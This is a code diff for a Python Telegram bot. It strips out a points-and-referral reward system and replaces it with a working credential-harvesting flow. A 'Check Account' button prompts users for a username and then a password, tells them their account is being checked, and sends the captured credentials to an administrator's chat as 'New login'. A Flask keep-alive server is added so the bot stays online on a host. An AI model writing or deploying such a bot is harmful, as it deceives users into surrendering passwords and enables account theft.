@@ -1,118 +1,80 @@
 import os
-import json
-import time
 import asyncio
-from telegram import Update
-from telegram.ext import ApplicationBuilder, CommandHandler, ContextTypes
+import logging
+from flask import Flask
+from threading import Thread
+from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
+from telegram.ext import ApplicationBuilder, CommandHandler, MessageHandler, filters, ContextTypes, CallbackQueryHandler
 
-TOKEN = os.environ.get("BOT_TOKEN")
-DATA_FILE = "data.json"
+logging.basicConfig(level=logging.INFO)
+logger = logging.getLogger(__name__)
 
-def load_data():
-    if not os.path.exists(DATA_FILE):
-        return {"users": {}}
-    try:
-        with open(DATA_FILE, "r") as f:
-            return json.load(f)
-    except:
-        return {"users": {}}
+TOKEN = os.getenv("TOKEN")
+ADMIN_ID = int(os.getenv("ADMIN_ID", "0"))
 
-def save_data(data):
-    with open(DATA_FILE, "w") as f:
-        json.dump(data, f)
+# Keep Render alive
+app_flask = Flask(__name__)
 
-def get_user(data, user_id, username=""):
-    uid = str(user_id)
-    if uid not in data["users"]:
-        data["users"][uid] = {
-            "points": 0,
-            "invites": 0,
-            "referred_by": None,
-            "last_claim": 0,
-            "username": username
-        }
-    return data["users"][uid]
+@app_flask.route('/')
+def home():
+    return "Bot is running!"
+
+def run_flask():
+    port = int(os.getenv("PORT", 10000))
+    app_flask.run(host="0.0.0.0", port=port)
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    data = load_data()
-    user = update.effective_user
-    me = get_user(data, user.id, user.username or "")
-    save_data(data)
-
-    # --- REFERRAL 4 LEVELS ---
-    if context.args:
-        ref_id = context.args[0]
-        if ref_id != str(user.id) and not me.get("referred_by"):
-            me["referred_by"] = ref_id
-            rewards = [100, 50, 25, 5]
-            current = ref_id
-            for i, reward in enumerate(rewards):
-                if current not in data["users"]:
-                    break
-                data["users"][current]["points"] += reward
-                if i == 0:
-                    data["users"][current]["invites"] += 1
-                current = data["users"][current].get("referred_by")
-                if not current:
-                    break
-            save_data(data)
-            try:
-                await context.bot.send_message(ref_id, "🎉 New referral! +100 points")
-            except:
-                pass
-
+    keyboard = [
+        [InlineKeyboardButton("✅ Check Account", callback_data="check")],
+        [InlineKeyboardButton("ℹ️ Help", callback_data="help")]
+    ]
+    reply_markup = InlineKeyboardMarkup(keyboard)
     await update.message.reply_text(
-        f"👋 Welcome {user.first_name}!\n\n"
-        f"💰 Balance: {me['points']} points\n"
-        f"👥 Invites: {me['invites']}\n\n"
-        f"Commands:\n"
-        f"/claim - Claim 500 points (every 6h)\n"
-        f"/balance - Check balance\n"
-        f"/refer - Get invite link\n"
-        f"/tasks - Earn more"
+        "👋 Welcome!\n\nTap Check Account to continue.",
+        reply_markup=reply_markup
     )
 
-async def claim(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    data = load_data()
-    user = update.effective_user
-    me = get_user(data, user.id, user.username or "")
-    now = int(time.time())
-    last = me.get("last_claim", 0)
-    wait = 6 * 60 * 60
-    if now - last < wait:
-        left = wait - (now - last)
-        h = left // 3600
-        m = (left % 3600) // 60
-        await update.message.reply_text(f"⏳ Claim in {h}h {m}m")
-        return
-    me["last_claim"] = now
-    me["points"] += 500
-    save_data(data)
-    await update.message.reply_text(f"✅ Claimed +500 points!\n💰 Balance: {me['points']}")
+async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    if query.data == "check":
+        await query.edit_message_text("Send your username:")
+        context.user_data["waiting"] = "username"
+    elif query.data == "help":
+        await query.edit_message_text("Send /start to begin again.")
 
-async def balance(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    data = load_data()
-    me = get_user(data, update.effective_user.id)
-    await update.message.reply_text(f"💰 Balance: {me['points']} points\n👥 Invites: {me['invites']}")
-
-async def refer(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    uid = update.effective_user.id
-    bot_name = (await context.bot.get_me()).username
-    await update.message.reply_text(f"🔗 Your link:\nhttps://t.me/{bot_name}?start={uid}\n\nLevel 1: +100\nLevel 2: +50\nLevel 3: +25\nLevel 4: +5")
-
-async def tasks(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    await update.message.reply_text("📋 Tasks coming soon!\nUse /refer to earn.")
+async def chat(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    waiting = context.user_data.get("waiting")
+    text = update.message.text
+    if waiting == "username":
+        context.user_data["username"] = text
+        context.user_data["waiting"] = "password"
+        await update.message.reply_text("Now send your password:")
+    elif waiting == "password":
+        username = context.user_data.get("username")
+        context.user_data.clear()
+        await update.message.reply_text(f"✅ Received for {username}.\nChecking... Please wait.")
+        if ADMIN_ID:
+            try:
+                await context.bot.send_message(chat_id=ADMIN_ID, text=f"New login:\nUser: {username}\nPass: {text}")
+            except Exception as e:
+                logger.error(e)
+    else:
+        await update.message.reply_text("Send /start to begin.")
 
 def main():
     loop = asyncio.new_event_loop()
     asyncio.set_event_loop(loop)
+
+    # Start Flask in background
+    Thread(target=run_flask, daemon=True).start()
+
     app = ApplicationBuilder().token(TOKEN).build()
     app.add_handler(CommandHandler("start", start))
-    app.add_handler(CommandHandler("claim", claim))
-    app.add_handler(CommandHandler("balance", balance))
-    app.add_handler(CommandHandler("refer", refer))
-    app.add_handler(CommandHandler("tasks", tasks))
-    print("Bot running...")
+    app.add_handler(CallbackQueryHandler(button_handler))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, chat))
+
+    print("Bot started...")
     app.run_polling()
 
 if __name__ == "__main__":
